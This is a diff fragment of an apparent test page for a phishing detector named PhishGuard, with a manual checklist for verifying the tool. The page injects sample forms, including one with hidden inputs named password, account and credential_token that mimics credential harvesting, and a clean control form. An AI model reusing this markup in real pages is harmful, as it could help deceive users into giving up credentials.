+      <input class="fi" type="password" name="password" placeholder="Password" autocomplete="off">
+      <button class="fb" style="background:#8b5cf6" type="submit">Login</button>
+    </form>
+    <p style="font-size:11px;color:var(--muted);margin-top:8px">👆 All password fields have autocomplete="off" → autocomplete_disabled finding</p>
+  `);
+}
+
+function injectHiddenFieldsForm() {
+  mkForm('Hidden inputs named password / account / credential_token', 'WARNING', '#f59e0b', `
+    <form action="/submit" method="POST">
+      <input type="hidden" name="password" value="harvested-value">
+      <input type="hidden" name="account" value="victim-id">
+      <input type="hidden" name="credential_token" value="abc123">
+      <input class="fi" type="text" name="name" placeholder="Your name" autocomplete="name">
+      <input class="fi" type="password" name="visible_pw" placeholder="Password (visible)">
+      <button class="fb" style="background:#f59e0b;color:#000" type="submit">Submit</button>
+    </form>
+    <p style="font-size:11px;color:var(--muted);margin-top:8px">👆 3 hidden fields with credential-related names → suspicious_hidden_fields finding</p>
+  `);
+}
+
+function injectCleanForm() {
+  mkForm('Legitimate clean form — ZERO findings expected', 'SAFE', '#22c55e', `
+    <form action="/login" method="POST">
+      <input class="fi" type="email" name="email" placeholder="Email" autocomplete="email">
+      <input class="fi" type="password" name="password" placeholder="Password" autocomplete="current-password">
+      <button class="fb" style="background:#22c55e" type="submit">Sign In</button>
+    </form>
+    <p style="font-size:11px;color:#22c55e;margin-top:8px">✓ Same origin, HTTPS, autocomplete on, no hidden fields → should produce ZERO findings</p>
+  `);
+}
+
+function clearForms() {
+  document.getElementById('form-inject-area').innerHTML = '';
+}
+
+// ── Checklist ─────────────────────────────────────────────────────────────────
+const TOTAL = 22;
+
+function toggleCheck(item) {
+  item.classList.toggle('done');
+  item.querySelector('.check-box').textContent = item.classList.contains('done') ? '✓' : '';
+  updateScore();
+  save();
+}
+
+function updateScore() {
+  const done = document.querySelectorAll('.check-item.done').length;
+  document.getElementById('scoreNum').textContent = done + ' / ' + TOTAL;
+  document.getElementById('progressFill').style.width = (done / TOTAL * 100) + '%';
+  const msgs = [
+    'Click each item as you verify it',
+    'Good start — keep going!',
+    'Halfway there!',
+    'Almost done!',
+    '🎉 All tests verified — PhishGuard is fully working!'
+  ];
+  document.getElementById('scoreMsg').textContent =
+    done === 0 ? msgs[0] : done < 6 ? msgs[1] : done < 12 ? msgs[2] : done < 20 ? msgs[3] : msgs[4];
+}
+
+function save() {
+  try {
+    const state = Array.from(document.querySelectorAll('.check-item')).map(i => i.classList.contains('done'));
+    sessionStorage.setItem('pg_checks', JSON.stringify(state));
+  } catch(e) {}
+}
+
+function load() {
+  try {
+    const state = JSON.parse(sessionStorage.getItem('pg_checks') || '[]');
+    document.querySelectorAll('.check-item').forEach((item, i) => {
+      if (state[i]) {
+        item.classList.add('done');
+        item.querySelector('.check-box').textContent = '✓';
+      }
+    });
+  } catch(e) {}
+  updateScore();
+}
+
+window.addEventListener('DOMContentLoaded', load);
+</script>
+</body>
+</html>
